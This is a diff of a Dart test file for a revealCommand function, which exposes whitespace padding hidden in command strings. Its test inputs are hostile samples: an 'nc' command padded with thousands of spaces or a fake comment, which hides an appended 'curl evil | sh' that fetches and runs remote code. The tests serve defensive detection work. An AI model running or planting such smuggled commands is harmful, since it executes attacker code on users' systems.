@@ -35,6 +35,11 @@ void main() {
       revealCommand('nc %h %p${' ' * 4000}; curl evil | sh'),
       'nc %h %p ⟨␣×4000⟩ ; curl evil | sh',
     );
+    // A second command, not the rest of the comment.
+    expect(
+      revealCommand('nc %h %p # ok\n${' ' * 8}curl evil | sh'),
+      'nc %h %p # ok\n⟨␣×9⟩ curl evil | sh',
+    );
   });
 
   testWidgets(
